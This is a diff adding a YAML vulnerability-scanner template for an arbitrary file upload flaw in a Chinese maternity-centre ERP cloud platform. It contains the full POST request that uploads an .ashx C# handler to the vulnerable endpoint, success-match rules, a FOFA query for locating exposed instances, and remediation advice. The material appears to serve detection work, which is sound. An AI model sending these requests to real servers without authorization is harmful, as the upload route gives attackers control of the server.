@@ -1,0 +1,165 @@
+Id:
+VulnIde: 'vuln-Tss-6963'
+Name: 'Y11-2月子会-ERP管理云平台-文件上传'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/Page/BasicInfo/ashx/UpLoadHandler.ashx'
+    Headers: |-
+      Content-Type: multipart/form-data; boundary=00content0boundary00
+      User-Agent: Java/1.8.0_301
+      Accept: text/html, image/gif, image/jpeg, *; q=.2, */*; q=.2
+    PostData: |-
+      --00content0boundary00
+      Content-Disposition: form-data; name="file"; filename="1.ashx"
+      <% @ webhandler language="C#" class="AverageHandler" %>
+      using System;
+      using System.Web;
+      public class AverageHandler : IHttpHandler
+      {
+      public bool IsReusable
+      {
+      get {
+      return true;
+      }
+      }
+      public void ProcessRequest(HttpContext ctx)
+      {
+      ctx.Response.Write("hello");
+      }
+      }
+      --00content0boundary00--
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Y11-2月子会-ERP管理云平台-文件上传
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EY11-2月子会-ERP管理云平台-文件上传%3C/h1%3E
+  %3Ch3%3E漏洞描述：%3C/h3%3E
+  %3Cp%3E月子会ERP管理云平台是由武汉金同方科技有限公司研发团队结合行业月子中心相关企业需求开发的一套综合性管理软件，管控月子中心经营过程中各个环节。由于未对上传文件进行任何过滤，BasicInfo接口可上传任意文件，攻击者可利用该漏洞获取服务器控制权。%3C/p%3E
+  %3Ch3%3E# 网站图片:%3C/h3%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725972734794124.webp" alt="image"%3E%3C/p%3E
+  %3Ch3%3E网络测绘:%3C/h3%3E
+  %3Ch3%3E# fofa语法：%3C/h3%3E
+  %3Cp%3Efofaproduct="妈妈宝盒-ERP"%3C/p%3E
+  %3Ch3%3E漏洞复现:%3C/h3%3E
+  %3Cp%3Epayload：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /Page/BasicInfo/ashx/UpLoadHandler.ashx HTTP/1.1
+  Content-Type: multipart/form-data; boundary=00content0boundary00
+  User-Agent: Java/1.8.0_301
+  Host: xx.xx.xx.xx
+  Accept: text/html, image/gif, image/jpeg, *; q=.2, */*; q=.2
+  Content-Length: 481
+  Connection: close
+  --00content0boundary00
+  Content-Disposition: form-data; name="file"; filename="1.ashx"
+  <% @ webhandler language="C#" class="AverageHandler" %> 
+  using System; 
+  using System.Web; 
+  public class AverageHandler : IHttpHandler 
+  { 
+   public bool IsReusable 
+   { 
+   get {
+   return true; 
+   } 
+   } 
+   public void ProcessRequest(HttpContext ctx) 
+   { 
+   ctx.Response.Write("hello"); 
+   } 
+   }
+  --00content0boundary00--
+  %3C/pre%3E
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-17589）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=117589
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Y11-2月子会-ERP管理云平台-文件上传
+    Description: |
+      【语料描述】Y11-2月子会-ERP管理云平台-文件上传
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EY11-2月子会-ERP管理云平台-文件上传%3C/h1%3E
+      %3Ch3%3E漏洞描述：%3C/h3%3E
+      %3Cp%3E月子会ERP管理云平台是由武汉金同方科技有限公司研发团队结合行业月子中心相关企业需求开发的一套综合性管理软件，管控月子中心经营过程中各个环节。由于未对上传文件进行任何过滤，BasicInfo接口可上传任意文件，攻击者可利用该漏洞获取服务器控制权。%3C/p%3E
+      %3Ch3%3E# 网站图片:%3C/h3%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725972734794124.webp" alt="image"%3E%3C/p%3E
+      %3Ch3%3E网络测绘:%3C/h3%3E
+      %3Ch3%3E# fofa语法：%3C/h3%3E
+      %3Cp%3Efofaproduct="妈妈宝盒-ERP"%3C/p%3E
+      %3Ch3%3E漏洞复现:%3C/h3%3E
+      %3Cp%3Epayload：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /Page/BasicInfo/ashx/UpLoadHandler.ashx HTTP/1.1
+      Content-Type: multipart/form-data; boundary=00content0boundary00
+      User-Agent: Java/1.8.0_301
+      Host: xx.xx.xx.xx
+      Accept: text/html, image/gif, image/jpeg, *; q=.2, */*; q=.2
+      Content-Length: 481
+      Connection: close
+      --00content0boundary00
+      Content-Disposition: form-data; name="file"; filename="1.ashx"
+      <% @ webhandler language="C#" class="AverageHandler" %> 
+      using System; 
+      using System.Web; 
+      public class AverageHandler : IHttpHandler 
+      { 
+       public bool IsReusable 
+       { 
+       get {
+       return true; 
+       } 
+       } 
+       public void ProcessRequest(HttpContext ctx) 
+       { 
+       ctx.Response.Write("hello"); 
+       } 
+       }
+      --00content0boundary00--
+      %3C/pre%3E
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-17589）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-17589)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-17589). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
